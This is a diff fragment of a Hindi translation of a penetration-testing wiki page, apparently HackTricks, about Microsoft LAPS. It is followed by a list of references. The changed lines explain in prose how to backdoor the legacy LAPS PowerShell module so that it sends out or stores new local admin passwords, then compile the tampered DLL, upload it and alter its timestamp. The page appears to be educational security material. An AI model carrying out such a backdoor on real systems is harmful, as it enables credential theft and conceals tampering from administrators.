-फिर नए `AdmPwd.PS.dll` को compile करें और उसे `C:\Tools\admpwd\Main\AdmPwd.PS\bin\Debug\AdmPwd.PS.dll` में machine पर upload करें (और modification time बदलें)।
+पुराने Microsoft LAPS का मूल स्रोत कोड [यहाँ](https://github.com/GreyCorbel/admpwd) मिल सकता है, इसलिए कोड में बैकडोर डालना संभव है (उदाहरण के लिए `Get-AdmPwdPassword` मेथड के भीतर, `Main/AdmPwd.PS/Main.cs` में), जो किसी तरह **नए पासवर्ड बाहर भेजे या उन्हें कहीं संग्रहीत करे**।
+
+फिर नया `AdmPwd.PS.dll` कंपाइल करें और उसे मशीन पर `C:\Tools\admpwd\Main\AdmPwd.PS\bin\Debug\AdmPwd.PS.dll` में अपलोड करें (और संशोधन समय बदलें)।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Microsoft LAPS का परिचय – Local Administrator Password Solution](https://4sysops.com/archives/introduction-to-microsoft-laps-local-administrator-password-solution/)
-- [2] [Windows Server Active Directory के लिए Windows LAPS schema और rights extensions](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-technical-reference)
-- [3] [Windows Server Active Directory के साथ Windows LAPS और Windows Server Active Directory शुरू करें](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-scenarios-windows-server-active-directory)
-- [4] [Windows LAPS account management modes](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-account-management-modes)
-- [5] [LAPS 2.0 Internals - XPN Infosec Blog](https://blog.xpnsec.com/lapsv2-internals/)
+- [1] [Microsoft LAPS का परिचय – स्थानीय व्यवस्थापक पासवर्ड समाधान](https://4sysops.com/archives/introduction-to-microsoft-laps-local-administrator-password-solution/)
+- [2] [Windows Server Active Directory के लिए Windows LAPS स्कीमा और अधिकार एक्सटेंशन](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-technical-reference)
+- [3] [Windows LAPS और Windows Server Active Directory के साथ शुरुआत करें](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-scenarios-windows-server-active-directory)
+- [4] [Windows LAPS खाता प्रबंधन मोड](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-account-management-modes)
+- [5] [LAPS 2.0 की आंतरिक कार्यप्रणाली - XPN Infosec ब्लॉग](https://blog.xpnsec.com/lapsv2-internals/)
 - [6] [LAPSToolkit - leoloobeek](https://github.com/leoloobeek/LAPSToolkit)
 
 {{#include ../../banners/hacktricks-training.md}}
